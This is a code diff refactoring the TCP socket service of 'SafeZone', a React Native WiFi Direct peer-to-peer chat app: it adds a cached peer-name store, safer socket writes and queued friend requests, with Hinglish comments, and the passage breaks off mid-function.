@@ -1,1076 +1,16 @@
-
-
-// import TcpSocket from "react-native-tcp-socket";
-// import { getConnectionInfo } from "react-native-wifi-p2p";
-
-// import { useChatStore } from "../store/useChatStore";
-// import { useContactStore } from "../store/useContactStore";
-// import { getLocalIdentity } from "./identityService";
-
-// /* ============================================================
-//    SAFEZONE TCP SERVICE (multi-peer)
-//    ------------------------------------------------------------
-//    - Works as a WiFi Direct Group Owner (TCP server, accepts many
-//      clients) OR as a Group Client (single TCP connection to GO).
-//    - Every socket is identified by a "hello" handshake carrying
-//      the sender's stable peerId.
-// ============================================================ */
-
-// const TCP_PORT = 6000;
-
-// let server = null;
-// let serverStarting = false;
-// let connectionStarting = false;
-
-// // peerId -> socket
-// const peerSockets = new Map();
-
-// // socket -> { peerId, name, deviceAddress, autoRequest, connected, closing }
-// const socketMeta = new Map();
-
-// // peerId -> [{ id, text, createdAt }]
-// const outbox = new Map();
-
-// /* ============================================================
-//    HELPERS
-// ============================================================ */
-
-// const makeId = () =>
-//     `${Date.now()}-${Math.random().toString(36).slice(2)}`;
-
-// const getTime = () =>
-//     new Date().toLocaleTimeString([], {
-//         hour: "2-digit",
-//         minute: "2-digit",
-//     });
-
-// /* ============================================================
-//    SOCKET LIFECYCLE SAFETY
-// ============================================================ */
-
-// const markSocketDead = (socket) => {
-//     if (!socket) return;
-
-//     const meta = socketMeta.get(socket);
-
-//     if (meta) {
-//         meta.connected = false;
-//         meta.closing = true;
-
-//         socketMeta.set(socket, meta);
-//     }
-// };
-
-// const isSocketUsable = (socket) => {
-//     if (!socket) return false;
-
-//     const meta = socketMeta.get(socket);
-
-//     // Main lifecycle protection.
-//     if (!meta || meta.connected !== true || meta.closing === true) {
-//         return false;
-//     }
-
-//     // Prevent writes to already destroyed sockets.
-//     if (socket.destroyed === true) {
-//         return false;
-//     }
-
-//     // If writable exists and is explicitly false, don't write.
-//     if (socket.writable === false) {
-//         return false;
-//     }
-
-//     return true;
-// };
-
-// /* ============================================================
-//    SAFE WRITE
-// ============================================================ */
-
-// const writePacket = (socket, packet) => {
-//     if (!isSocketUsable(socket)) {
-//         return false;
-//     }
-
-//     try {
-//         // Re-check immediately before native write.
-//         if (!isSocketUsable(socket)) {
-//             return false;
-//         }
-
-//         const payload = `${JSON.stringify(packet)}\n`;
-
-//         socket.write(payload, () => {
-//             // Keep callback lightweight.
-//             // Native error/close/end events handle lifecycle.
-//         });
-
-//         return true;
-//     } catch (error) {
-//         console.error(
-//             "SafeZone writePacket error:",
-//             error?.message || error
-//         );
-
-//         markSocketDead(socket);
-//         detachSocket(socket);
-
-//         return false;
-//     }
-// };
-
-// const anySocketOnline = () => peerSockets.size > 0;
-
-// const refreshGlobalStatus = () => {
-//     useChatStore
-//         .getState()
-//         .setConnectionStatus(anySocketOnline());
-// };
-
-// export const isPeerOnline = (peerId) =>
-//     peerSockets.has(peerId);
-
-// /* ============================================================
-//    INCOMING PACKET HANDLING
-// ============================================================ */
-
-// const handleHello = async (socket, packet) => {
-//     const meta = socketMeta.get(socket) || {};
-
-//     if (!packet?.peerId) {
-//         console.log("Ignoring hello without peerId");
-//         return;
-//     }
-
-//     meta.peerId = packet.peerId;
-//     meta.name = packet.name || "SafeZone User";
-//     meta.connected = true;
-//     meta.closing = false;
-
-//     socketMeta.set(socket, meta);
-
-//     /*
-//      * If this peer reconnects, retire the old socket.
-//      * This prevents two sockets from representing one peer.
-//      */
-
-//     const oldSocket = peerSockets.get(packet.peerId);
-
-//     if (oldSocket && oldSocket !== socket) {
-//         console.log(
-//             "Replacing old TCP socket for peer:",
-//             packet.peerId
-//         );
-
-//         markSocketDead(oldSocket);
-
-//         try {
-//             oldSocket.destroy?.();
-//         } catch (error) {
-//             console.log(
-//                 "Old TCP socket destroy error:",
-//                 error?.message || error
-//             );
-//         }
-
-//         detachSocket(oldSocket);
-//     }
-
-//     peerSockets.set(packet.peerId, socket);
-
-//     refreshGlobalStatus();
-
-//     const contactStore = useContactStore.getState();
-
-//     if (contactStore.isAlreadyContact(packet.peerId)) {
-//         await contactStore.updateContactStatus(
-//             packet.peerId,
-//             "online"
-//         );
-
-//         flushOutboxFor(packet.peerId);
-//         return;
-//     }
-
-//     // I initiated this connection specifically to add a friend.
-//     if (
-//         meta.autoRequest &&
-//         !contactStore.hasSentRequestTo(packet.peerId)
-//     ) {
-//         const me = await getLocalIdentity();
-
-//         const requestId = makeId();
-
-//         writePacket(socket, {
-//             type: "friend_request",
-//             requestId,
-//             fromPeerId: me.id,
-//             fromName: me.name,
-//         });
-
-//         await contactStore.addSentRequest({
-//             toPeerId: packet.peerId,
-//             toName: meta.name,
-//             deviceAddress: meta.deviceAddress,
-//         });
-//     }
-// };
-
-// const handleFriendRequest = async (socket, packet) => {
-//     const meta = socketMeta.get(socket) || {};
-
-//     await useContactStore.getState().addPendingRequest({
-//         requestId: packet.requestId,
-//         fromPeerId: packet.fromPeerId,
-//         fromName: packet.fromName,
-//         deviceAddress: meta.deviceAddress || "",
-//     });
-// };
-
-// const handleFriendAccept = async (socket, packet) => {
-//     const meta = socketMeta.get(socket) || {};
-
-//     await useContactStore
-//         .getState()
-//         .resolveSentRequestAccepted(
-//             packet.fromPeerId,
-//             packet.fromName,
-//             meta.deviceAddress
-//         );
-
-//     flushOutboxFor(packet.fromPeerId);
-// };
-
-// const handleFriendReject = async (packet) => {
-//     await useContactStore
-//         .getState()
-//         .removeSentRequest(packet.fromPeerId);
-// };
-
-// const handleChat = async (
-//     packet,
-//     fromPeerId,
-//     fromName
-// ) => {
-//     useChatStore.getState().addMessage(
-//         fromPeerId,
-//         {
-//             id: packet.messageId || makeId(),
-//             text: packet.text,
-//             sender: fromPeerId,
-//             senderName: fromName,
-//             time: getTime(),
-//             createdAt: packet.createdAt || Date.now(),
-//             status: "sent",
-//         },
-//         {
-//             type: "direct",
-//             name: fromName,
-//         }
-//     );
-// };
-
-// const handleGroupCreate = async (packet) => {
-//     useChatStore
-//         .getState()
-//         .ensureConversation(packet.groupId, {
-//             type: "group",
-//             name: packet.groupName,
-//             memberIds: packet.memberIds || [],
-//         });
-// };
-
-// const handleGroupMessage = async (packet) => {
-//     useChatStore.getState().addMessage(
-//         packet.groupId,
-//         {
-//             id: packet.messageId || makeId(),
-//             text: packet.text,
-//             sender: packet.fromPeerId,
-//             senderName: packet.fromName,
-//             time: getTime(),
-//             createdAt: packet.createdAt || Date.now(),
-//             status: "sent",
-//         },
-//         {
-//             type: "group",
-//             name: packet.groupName,
-//             memberIds: packet.memberIds,
-//         }
-//     );
-// };
-
-// const routePacket = async (socket, packet) => {
-//     const meta = socketMeta.get(socket) || {};
-
-//     switch (packet.type) {
-//         case "hello":
-//             return handleHello(socket, packet);
-
-//         case "friend_request":
-//             return handleFriendRequest(socket, packet);
-
-//         case "friend_accept":
-//             return handleFriendAccept(socket, packet);
-
-//         case "friend_reject":
-//             return handleFriendReject(packet);
-
-//         case "chat":
-//             return handleChat(
-//                 packet,
-//                 meta.peerId,
-//                 meta.name
-//             );
-
-//         case "group_create":
-//             return handleGroupCreate(packet);
-
-//         case "group_message":
-//             return handleGroupMessage(packet);
-
-//         default:
-//             console.log(
-//                 "Unknown packet type:",
-//                 packet.type
-//             );
-//     }
-// };
-
-// const handleIncomingData = (socket) => (data) => {
-//     try {
-//         const raw = data?.toString?.();
-
-//         if (!raw) return;
-
-//         const chunks = raw
-//             .split("\n")
-//             .map((x) => x.trim())
-//             .filter(Boolean);
-
-//         chunks.forEach((chunk) => {
-//             try {
-//                 const packet = JSON.parse(chunk);
-
-//                 routePacket(socket, packet);
-//             } catch (error) {
-//                 console.log(
-//                     "Ignoring malformed packet:",
-//                     chunk
-//                 );
-//             }
-//         });
-//     } catch (error) {
-//         console.error(
-//             "Incoming TCP data error:",
-//             error
-//         );
-//     }
-// };
-
-// /* ============================================================
-//    DETACH SOCKET
-// ============================================================ */
-
-// const detachSocket = (socket) => {
-//     if (!socket) return;
-
-//     const meta = socketMeta.get(socket);
-
-//     if (meta) {
-//         meta.connected = false;
-//         meta.closing = true;
-
-//         socketMeta.set(socket, meta);
-//     }
-
-//     if (meta?.peerId) {
-//         /*
-//          * IMPORTANT:
-//          * Old socket must not take a newer socket offline.
-//          */
-
-//         if (peerSockets.get(meta.peerId) === socket) {
-//             peerSockets.delete(meta.peerId);
-
-//             useContactStore
-//                 .getState()
-//                 .updateContactStatus(
-//                     meta.peerId,
-//                     "offline"
-//                 );
-//         }
-//     }
-
-//     socketMeta.delete(socket);
-
-//     refreshGlobalStatus();
-// };
-
-// /* ============================================================
-//    ATTACH SOCKET
-// ============================================================ */
-
-// const attachSocket = (socket, extraMeta = {}) => {
-//     if (!socket) return;
-
-//     socketMeta.set(socket, {
-//         ...extraMeta,
-//         connected: true,
-//         closing: false,
-//     });
-
-//     socket.on(
-//         "data",
-//         handleIncomingData(socket)
-//     );
-
-//     socket.on("error", (error) => {
-//         console.log(
-//             "SafeZone TCP socket error:",
-//             error?.message || error
-//         );
-
-//         markSocketDead(socket);
-//         detachSocket(socket);
-//     });
-
-//     socket.on("close", () => {
-//         console.log(
-//             "SafeZone TCP socket closed"
-//         );
-
-//         markSocketDead(socket);
-//         detachSocket(socket);
-//     });
-
-//     socket.on("end", () => {
-//         console.log(
-//             "SafeZone TCP socket ended"
-//         );
-
-//         markSocketDead(socket);
-//         detachSocket(socket);
-//     });
-// };
-
-// /* ============================================================
-//    START TCP SERVER
-// ============================================================ */
-
-// export const startTcpServer = async () => {
-//     if (server) return true;
-
-//     if (serverStarting) return true;
-
-//     serverStarting = true;
-
-//     try {
-//         server = TcpSocket.createServer(
-//             async (socket) => {
-//                 console.log(
-//                     "SafeZone TCP client connected"
-//                 );
-
-//                 attachSocket(socket, {});
-
-//                 const me = await getLocalIdentity();
-
-//                 writePacket(socket, {
-//                     type: "hello",
-//                     peerId: me.id,
-//                     name: me.name,
-//                 });
-//             }
-//         );
-
-//         server.on("error", (error) => {
-//             const message = String(
-//                 error?.message || error
-//             );
-
-//             if (message.includes("EADDRINUSE")) {
-//                 console.log(
-//                     "TCP port already in use, keeping existing server."
-//                 );
-
-//                 return;
-//             }
-
-//             console.error(
-//                 "TCP server error:",
-//                 error
-//             );
-//         });
-
-//         server.on("close", () => {
-//             console.log(
-//                 "SafeZone TCP server closed"
-//             );
-
-//             server = null;
-//         });
-
-//         server.listen({
-//             port: TCP_PORT,
-//             host: "0.0.0.0",
-//         });
-
-//         return true;
-//     } catch (error) {
-//         console.error(
-//             "TCP server start failed:",
-//             error
-//         );
-
-//         try {
-//             server?.close();
-//         } catch { }
-
-//         server = null;
-
-//         return false;
-//     } finally {
-//         serverStarting = false;
-//     }
-// };
-
-// /* ============================================================
-//    CONNECT TCP CLIENT
-// ============================================================ */
-
-// const connectTcpClient = async (opts = {}) => {
-//     if (connectionStarting) {
-//         return false;
-//     }
-
-//     connectionStarting = true;
-
-//     try {
-//         const info = await getConnectionInfo();
-
-//         if (!info?.groupFormed) {
-//             return false;
-//         }
-
-//         if (info.isGroupOwner) {
-//             const result =
-//                 await startTcpServer();
-
-//             return result;
-//         }
-
-//         let host = info.groupOwnerAddress;
-
-//         if (
-//             typeof host === "object" &&
-//             host !== null
-//         ) {
-//             host =
-//                 host.hostAddress ||
-//                 host.ipAddress ||
-//                 host.host ||
-//                 host.address ||
-//                 "";
-//         }
-
-//         host = String(host || "").trim();
-
-//         if (!host) {
-//             return false;
-//         }
-
-//         return await new Promise((resolve) => {
-//             let settled = false;
-
-//             const finish = (value) => {
-//                 if (settled) return;
-
-//                 settled = true;
-//                 connectionStarting = false;
-
-//                 resolve(value);
-//             };
-
-//             const socket =
-//                 TcpSocket.createConnection(
-//                     {
-//                         port: TCP_PORT,
-//                         host,
-//                     },
-//                     async () => {
-//                         console.log(
-//                             "SafeZone TCP client connected to GO"
-//                         );
-
-//                         attachSocket(socket, {
-//                             deviceAddress:
-//                                 opts.deviceAddress || "",
-//                             autoRequest:
-//                                 Boolean(
-//                                     opts.autoRequest
-//                                 ),
-//                         });
-
-//                         const me =
-//                             await getLocalIdentity();
-
-//                         writePacket(socket, {
-//                             type: "hello",
-//                             peerId: me.id,
-//                             name: me.name,
-//                         });
-
-//                         finish(true);
-//                     }
-//                 );
-
-//             socket.on("error", (error) => {
-//                 console.log(
-//                     "TCP client error:",
-//                     error?.message || error
-//                 );
-
-//                 /*
-//                  * If connection fails before attachSocket(),
-//                  * there may be no socketMeta entry yet.
-//                  */
-
-//                 markSocketDead(socket);
-
-//                 if (socketMeta.has(socket)) {
-//                     detachSocket(socket);
-//                 }
-
-//                 finish(false);
-//             });
-
-//             socket.on("close", () => {
-//                 console.log(
-//                     "TCP client connection closed before/after connect"
-//                 );
-
-//                 markSocketDead(socket);
-
-//                 if (socketMeta.has(socket)) {
-//                     detachSocket(socket);
-//                 }
-
-//                 finish(false);
-//             });
-//         });
-//     } catch (error) {
-//         console.error(
-//             "TCP client connection failed:",
-//             error
-//         );
-
-//         return false;
-//     } finally {
-//         connectionStarting = false;
-//     }
-// };
-
-// /* ============================================================
-//    PUBLIC: MAINTAIN CONNECTION
-// ============================================================ */
-
-// export const startChatConnection = async () => {
-//     try {
-//         const info = await getConnectionInfo();
-
-//         if (!info?.groupFormed) {
-//             return false;
-//         }
-
-//         return await connectTcpClient();
-//     } catch (error) {
-//         console.error(
-//             "startChatConnection error:",
-//             error
-//         );
-
-//         return false;
-//     }
-// };
-
-// /* ============================================================
-//    PUBLIC: CONNECT + SEND FRIEND REQUEST
-// ============================================================ */
-
-// export const connectAndRequestFriend = async (
-//     deviceAddress
-// ) => {
-//     const ok =
-//         await connectTcpClient({
-//             deviceAddress,
-//             autoRequest: true,
-//         });
-
-//     return ok;
-// };
-
-// /* ============================================================
-//    PUBLIC: RESPOND TO FRIEND REQUEST
-// ============================================================ */
-
-// export const respondToFriendRequest = async (
-//     requestId,
-//     accept
-// ) => {
-//     const contactStore =
-//         useContactStore.getState();
-
-//     const request =
-//         contactStore.pendingRequests.find(
-//             (r) => r.requestId === requestId
-//         );
-
-//     if (!request) return false;
-
-//     const socket =
-//         peerSockets.get(request.fromPeerId);
-
-//     if (accept) {
-//         const me =
-//             await getLocalIdentity();
-
-//         writePacket(socket, {
-//             type: "friend_accept",
-//             fromPeerId: me.id,
-//             fromName: me.name,
-//         });
-
-//         await contactStore.acceptPendingRequest(
-//             requestId
-//         );
-//     } else {
-//         writePacket(socket, {
-//             type: "friend_reject",
-//         });
-
-//         await contactStore.rejectPendingRequest(
-//             requestId
-//         );
-//     }
-
-//     return true;
-// };
-
-// /* ============================================================
-//    PUBLIC: SEND DIRECT MESSAGE
-// ============================================================ */
-
-// export const sendDirectMessage = (
-//     peerId,
-//     text,
-//     contactName
-// ) => {
-//     const cleanText =
-//         String(text || "").trim();
-
-//     if (!cleanText || !peerId) {
-//         return false;
-//     }
-
-//     const messageId = makeId();
-
-//     const socket =
-//         peerSockets.get(peerId);
-
-//     const delivered =
-//         isSocketUsable(socket) &&
-//         writePacket(socket, {
-//             type: "chat",
-//             text: cleanText,
-//             messageId,
-//             createdAt: Date.now(),
-//         });
-
-//     if (!delivered) {
-//         const queue =
-//             outbox.get(peerId) || [];
-
-//         queue.push({
-//             id: messageId,
-//             text: cleanText,
-//             createdAt: Date.now(),
-//         });
-
-//         outbox.set(peerId, queue);
-//     }
-
-//     useChatStore.getState().addMessage(
-//         peerId,
-//         {
-//             id: messageId,
-//             text: cleanText,
-//             sender: "me",
-//             time: getTime(),
-//             status: delivered
-//                 ? "sent"
-//                 : "pending",
-//         },
-//         {
-//             type: "direct",
-//             name: contactName,
-//         }
-//     );
-
-//     return true;
-// };
-
-// /* ============================================================
-//    OUTBOX
-// ============================================================ */
-
-// const flushOutboxFor = (peerId) => {
-//     const socket =
-//         peerSockets.get(peerId);
-
-//     if (!isSocketUsable(socket)) {
-//         return;
-//     }
-
-//     const queue =
-//         outbox.get(peerId) || [];
-
-//     if (!queue.length) {
-//         return;
-//     }
-
-//     const remaining = [];
-
-//     queue.forEach((item) => {
-//         const delivered =
-//             writePacket(socket, {
-//                 type: "chat",
-//                 text: item.text,
-//                 messageId: item.id,
-//                 createdAt: item.createdAt,
-//             });
-
-//         if (delivered) {
-//             useChatStore
-//                 .getState()
-//                 .updateMessageStatus(
-//                     peerId,
-//                     item.id,
-//                     "sent"
-//                 );
-//         } else {
-//             // IMPORTANT:
-//             // Don't lose failed messages.
-//             remaining.push(item);
-//         }
-//     });
-
-//     if (remaining.length) {
-//         outbox.set(
-//             peerId,
-//             remaining
-//         );
-//     } else {
-//         outbox.delete(peerId);
-//     }
-// };
-
-// export const flushOutbox = async () => {
-//     peerSockets.forEach(
-//         (_socket, peerId) =>
-//             flushOutboxFor(peerId)
-//     );
-// };
-
-// /* ============================================================
-//    GROUPS
-// ============================================================ */
-
-// export const createGroup = async (
-//     groupName,
-//     memberPeerIds
-// ) => {
-//     const me =
-//         await getLocalIdentity();
-
-//     const groupId =
-//         `grp_${makeId()}`;
-
-//     useChatStore
-//         .getState()
-//         .ensureConversation(
-//             groupId,
-//             {
-//                 type: "group",
-//                 name: groupName,
-//                 memberIds: [
-//                     me.id,
-//                     ...memberPeerIds,
-//                 ],
-//             }
-//         );
-
-//     memberPeerIds.forEach(
-//         (peerId) => {
-//             const socket =
-//                 peerSockets.get(peerId);
-
-//             writePacket(socket, {
-//                 type: "group_create",
-//                 groupId,
-//                 groupName,
-//                 memberIds: [
-//                     me.id,
-//                     ...memberPeerIds,
-//                 ],
-//             });
-//         }
-//     );
-
-//     return groupId;
-// };
-
-// export const sendGroupMessage = async (
-//     groupId,
-//     text
-// ) => {
-//     const cleanText =
-//         String(text || "").trim();
-
-//     if (!cleanText) {
-//         return false;
-//     }
-
-//     const me =
-//         await getLocalIdentity();
-
-//     const conversation =
-//         useChatStore
-//             .getState()
-//             .conversations[groupId];
-
-//     const memberIds =
-//         conversation?.memberIds || [];
-
-//     const messageId = makeId();
-//     const createdAt = Date.now();
-
-//     memberIds
-//         .filter((id) => id !== me.id)
-//         .forEach((peerId) => {
-//             const socket =
-//                 peerSockets.get(peerId);
-
-//             writePacket(socket, {
-//                 type: "group_message",
-//                 groupId,
-//                 groupName:
-//                     conversation?.name,
-//                 memberIds,
-//                 text: cleanText,
-//                 messageId,
-//                 createdAt,
-//                 fromPeerId: me.id,
-//                 fromName: me.name,
-//             });
-//         });
-
-//     useChatStore.getState().addMessage(
-//         groupId,
-//         {
-//             id: messageId,
-//             text: cleanText,
-//             sender: "me",
-//             time: getTime(),
-//             status: "sent",
-//         },
-//         {
-//             type: "group",
-//             name: conversation?.name,
-//             memberIds,
-//         }
-//     );
-
-//     return true;
-// };
-
-// /* ============================================================
-//    CLOSE / SHUTDOWN
-// ============================================================ */
-
-// export const closeConnection = (peerId) => {
-//     const socket =
-//         peerSockets.get(peerId);
-
-//     if (!socket) return;
-
-//     /*
-//      * IMPORTANT:
-//      * Mark dead BEFORE destroy().
-//      * This prevents another JS task from calling write()
-//      * while native cleanup is happening.
-//      */
-
-//     markSocketDead(socket);
-
-//     if (peerSockets.get(peerId) === socket) {
-//         peerSockets.delete(peerId);
-//     }
-
-//     try {
-//         socket.destroy?.();
-//     } catch (error) {
-//         console.log(
-//             "TCP socket destroy error:",
-//             error?.message || error
-//         );
-//     }
-
-//     detachSocket(socket);
-// };
-
-// export const shutdownSocketService = () => {
-//     peerSockets.forEach((socket) => {
-//         markSocketDead(socket);
-
-//         try {
-//             socket?.destroy?.();
-//         } catch (error) {
-//             console.log(
-//                 "TCP shutdown socket destroy error:",
-//                 error?.message || error
-//             );
-//         }
-//     });
-
-//     peerSockets.clear();
-//     socketMeta.clear();
-
-//     try {
-//         server?.close();
-//     } catch (error) {
-//         console.log(
-//             "TCP server close error:",
-//             error?.message || error
-//         );
-//     }
-
-//     server = null;
-
-//     useChatStore
-//         .getState()
-//         .setConnectionStatus(false);
-// };
-
+import AsyncStorage from "@react-native-async-storage/async-storage";
 import TcpSocket from "react-native-tcp-socket";
 import { getConnectionInfo } from "react-native-wifi-p2p";
 
 import { useChatStore } from "../store/useChatStore";
 import { useContactStore } from "../store/useContactStore";
 import { getLocalIdentity } from "./identityService";
+// NAYA: WiFi Direct level connection banane ke liye — pehle ye kahin call hi
+// nahi hota tha, isliye naye device se pehli baar connect karna fail hota tha
+import { connectToDevice } from "./wifiService";
 
 const TCP_PORT = 6000;
+const PEER_NAME_CACHE_KEY = "@safezone_peer_name_cache_v1";
 
 let server = null;
 let serverStarting = false;
@@ -1078,1353 +18,694 @@ let connectionStarting = false;
 
 const peerSockets = new Map();
 const socketMeta = new Map();
-
 const outbox = new Map();
 
+// NAYA: deviceAddress -> name cache (Discover tab me naam turant dikhane ke liye)
+let peerNameCache = {};
+let peerNameCachePrimed = false;
+const identitySubscribers = new Set();
+
+const makeId = () => `${Date.now()}-${Math.random().toString(36).slice(2)}`;
+const getTime = () => new Date().toLocaleTimeString([], { hour: "2-digit", minute: "2-digit" });
+
 /* ============================================================
-   HELPERS
+   PEER NAME CACHE  (ye functions HomeScreen import karta tha
+   lekin ye pehle is file me exist hi nahi karte the -> crash)
 ============================================================ */
 
-const makeId = () =>
-    `${Date.now()}-${Math.random()
-        .toString(36)
-        .slice(2)}`;
+const persistPeerNameCache = async () => {
+    try {
+        await AsyncStorage.setItem(PEER_NAME_CACHE_KEY, JSON.stringify(peerNameCache));
+    } catch (error) { }
+};
 
-const getTime = () =>
-    new Date().toLocaleTimeString([], {
-        hour: "2-digit",
-        minute: "2-digit",
+// App start hote hi ek baar call karo — AsyncStorage se cache load karta hai
+export const primePeerNameCache = async () => {
+    if (peerNameCachePrimed) return peerNameCache;
+    try {
+        const stored = await AsyncStorage.getItem(PEER_NAME_CACHE_KEY);
+        if (stored) {
+            const parsed = JSON.parse(stored);
+            if (parsed && typeof parsed === "object") {
+                peerNameCache = parsed;
+            }
+        }
+    } catch (error) { }
+    peerNameCachePrimed = true;
+    return peerNameCache;
+};
+
+// Synchronous read — Discover list render karte waqt turant naam dene ke liye
+export const getCachedPeerName = (deviceAddress) => {
+    if (!deviceAddress) return null;
+    return peerNameCache[deviceAddress] || null;
+};
+
+const setCachedPeerName = (deviceAddress, name) => {
+    if (!deviceAddress || !name) return;
+    if (peerNameCache[deviceAddress] === name) return;
+    peerNameCache = { ...peerNameCache, [deviceAddress]: name };
+    persistPeerNameCache();
+    identitySubscribers.forEach((cb) => {
+        try { cb({ deviceAddress, name }); } catch { }
     });
+};
 
-/* ============================================================
-   SOCKET SAFETY
-============================================================ */
+// Naam update hote hi live listen karne ke liye (HomeScreen isko use karta hai)
+export const subscribeToPeerIdentity = (callback) => {
+    if (typeof callback !== "function") return () => { };
+    identitySubscribers.add(callback);
+    return () => identitySubscribers.delete(callback);
+};
 
 const markSocketDead = (socket) => {
     if (!socket) return;
-
     const meta = socketMeta.get(socket);
-
     if (meta) {
         meta.connected = false;
         meta.closing = true;
-
         socketMeta.set(socket, meta);
     }
 };
 
 const isSocketUsable = (socket) => {
     if (!socket) return false;
+    if (socket._id === undefined || socket._id === null) return false;
 
     const meta = socketMeta.get(socket);
-
-    if (
-        !meta ||
-        meta.connected !== true ||
-        meta.closing === true
-    ) {
-        return false;
-    }
-
-    if (socket.destroyed === true) {
-        return false;
-    }
-
-    if (socket.writable === false) {
-        return false;
-    }
-
+    if (!meta || meta.connected !== true || meta.closing === true) return false;
+    if (socket.destroyed === true || socket.writable === false) return false;
     return true;
 };
 
-/* ============================================================
-   DETACH
-============================================================ */
-
 const detachSocket = (socket) => {
     if (!socket) return;
-
     const meta = socketMeta.get(socket);
-
     if (meta) {
         meta.connected = false;
         meta.closing = true;
-
         socketMeta.set(socket, meta);
     }
 
     if (meta?.peerId) {
-        if (
-            peerSockets.get(meta.peerId) ===
-            socket
-        ) {
+        if (peerSockets.get(meta.peerId) === socket) {
             peerSockets.delete(meta.peerId);
-
-            useContactStore
-                .getState()
-                .updateContactStatus(
-                    meta.peerId,
-                    "offline",
-                );
+            useContactStore.getState().updateContactStatus(meta.peerId, "offline");
         }
     }
 
     socketMeta.delete(socket);
-
     refreshGlobalStatus();
 };
 
-/* ============================================================
-   SAFE WRITE
-============================================================ */
-
-const writePacket = (
-    socket,
-    packet,
-) => {
-    if (!isSocketUsable(socket)) {
-        return false;
-    }
+const writePacket = (socket, packet) => {
+    if (!isSocketUsable(socket)) return false;
 
     try {
-        if (!isSocketUsable(socket)) {
-            return false;
-        }
-
-        const payload =
-            `${JSON.stringify(packet)}\n`;
-
-        socket.write(payload);
-
+        const payload = `${JSON.stringify(packet)}\n`;
+        // FIX: callback pass karo taaki agar native side pe socket already
+        // mar chuka hai ("No socket with id X") to wo error yahan JS me
+        // aaye, exception throw na ho aur crash/spam na ho.
+        socket.write(payload, "utf8", (error) => {
+            if (error) {
+                markSocketDead(socket);
+                detachSocket(socket);
+            }
+        });
         return true;
     } catch (error) {
-        console.error(
-            "SafeZone writePacket error:",
-            error?.message || error,
-        );
-
         markSocketDead(socket);
         detachSocket(socket);
-
         return false;
     }
 };
 
-/* ============================================================
-   GLOBAL STATUS
-============================================================ */
-
-const anySocketOnline = () =>
-    peerSockets.size > 0;
+const anySocketOnline = () => peerSockets.size > 0;
 
 const refreshGlobalStatus = () => {
-    useChatStore
-        .getState()
-        .setConnectionStatus(
-            anySocketOnline(),
-        );
+    useChatStore.getState().setConnectionStatus(anySocketOnline());
 };
 
-export const isPeerOnline = (
-    peerId,
-) => peerSockets.has(peerId);
+export const isPeerOnline = (peerId) => peerSockets.has(peerId);
 
-/* ============================================================
-   HELLO
-============================================================ */
-
-const handleHello = async (
-    socket,
-    packet,
-) => {
-    const meta =
-        socketMeta.get(socket) || {};
-
-    if (!packet?.peerId) {
-        console.log(
-            "Ignoring hello without peerId",
-        );
-        return;
-    }
+const handleHello = async (socket, packet) => {
+    const meta = socketMeta.get(socket) || {};
+    if (!packet?.peerId) return;
 
     meta.peerId = packet.peerId;
-    meta.name =
-        packet.name || "SafeZone User";
+    meta.name = packet.name || "SafeZone User";
     meta.connected = true;
     meta.closing = false;
-
     socketMeta.set(socket, meta);
 
-    const oldSocket =
-        peerSockets.get(packet.peerId);
+    // Jis address se connect kiya tha usi ke against naam cache karo
+    // (taaki Discover tab me "Nearby User" ki jagah asli naam dikhe)
+    if (meta.deviceAddress) {
+        setCachedPeerName(meta.deviceAddress, meta.name);
+    }
 
-    if (
-        oldSocket &&
-        oldSocket !== socket
-    ) {
-        console.log(
-            "Replacing old TCP socket for peer:",
-            packet.peerId,
-        );
-
+    const oldSocket = peerSockets.get(packet.peerId);
+    if (oldSocket && oldSocket !== socket) {
         markSocketDead(oldSocket);
-
-        try {
-            oldSocket.destroy?.();
-        } catch { }
-
+        try { oldSocket.destroy?.(); } catch { }
         detachSocket(oldSocket);
     }
 
-    peerSockets.set(
-        packet.peerId,
-        socket,
-    );
-
+    peerSockets.set(packet.peerId, socket);
     refreshGlobalStatus();
 
-    const contactStore =
-        useContactStore.getState();
+    const contactStore = useContactStore.getState();
 
-    if (
-        contactStore.isAlreadyContact(
-            packet.peerId,
-        )
-    ) {
-        await contactStore.updateContactStatus(
-            packet.peerId,
-            "online",
-        );
-
+    if (contactStore.isAlreadyContact(packet.peerId)) {
+        await contactStore.updateContactStatus(packet.peerId, "online");
         flushOutboxFor(packet.peerId);
-
         return;
     }
 
-    if (
-        meta.autoRequest &&
-        !contactStore.hasSentRequestTo(
-            packet.peerId,
-        )
-    ) {
-        const me =
-            await getLocalIdentity();
-
+    if (meta.autoRequest && !contactStore.hasSentRequestTo(packet.peerId)) {
+        const me = await getLocalIdentity();
         const requestId = makeId();
 
-        writePacket(socket, {
+        const delivered = writePacket(socket, {
             type: "friend_request",
             requestId,
             fromPeerId: me.id,
             fromName: me.name,
         });
 
+        // FIX: agar write us waqt fail ho gaya (stale/broken socket), to
+        // request ko outbox me daal do — agli 5s cycle me flushOutbox()
+        // dobara try karega jab socket phir se usable hoga.
+        if (!delivered) {
+            const queue = outbox.get(packet.peerId) || [];
+            queue.push({
+                id: requestId,
+                isControlPacket: true,
+                controlPacket: {
+                    type: "friend_request",
+                    requestId,
+                    fromPeerId: me.id,
+                    fromName: me.name,
+                },
+            });
+            outbox.set(packet.peerId, queue);
+        }
+
         await contactStore.addSentRequest({
             toPeerId: packet.peerId,
             toName: meta.name,
-            deviceAddress:
-                meta.deviceAddress,
+            deviceAddress: meta.deviceAddress,
+            requestId,
         });
     }
 };
 
-/* ============================================================
-   FRIEND REQUESTS
-============================================================ */
-
-const handleFriendRequest = async (
-    socket,
-    packet,
-) => {
-    const meta =
-        socketMeta.get(socket) || {};
-
-    await useContactStore
-        .getState()
-        .addPendingRequest({
-            requestId: packet.requestId,
-            fromPeerId: packet.fromPeerId,
-            fromName: packet.fromName,
-            deviceAddress:
-                meta.deviceAddress || "",
-        });
+const handleFriendRequest = async (socket, packet) => {
+    const meta = socketMeta.get(socket) || {};
+    await useContactStore.getState().addPendingRequest({
+        requestId: packet.requestId,
+        fromPeerId: packet.fromPeerId,
+        fromName: packet.fromName,
+        deviceAddress: meta.deviceAddress || "",
+    });
 };
 
-const handleFriendAccept = async (
-    socket,
-    packet,
-) => {
-    const meta =
-        socketMeta.get(socket) || {};
-
-    await useContactStore
-        .getState()
-        .resolveSentRequestAccepted(
-            packet.fromPeerId,
-            packet.fromName,
-            meta.deviceAddress,
-        );
-
-    flushOutboxFor(
+const handleFriendAccept = async (socket, packet) => {
+    const meta = socketMeta.get(socket) || {};
+    await useContactStore.getState().resolveSentRequestAccepted(
         packet.fromPeerId,
+        packet.fromName,
+        meta.deviceAddress,
     );
+    flushOutboxFor(packet.fromPeerId);
 };
 
-const handleFriendReject = async (
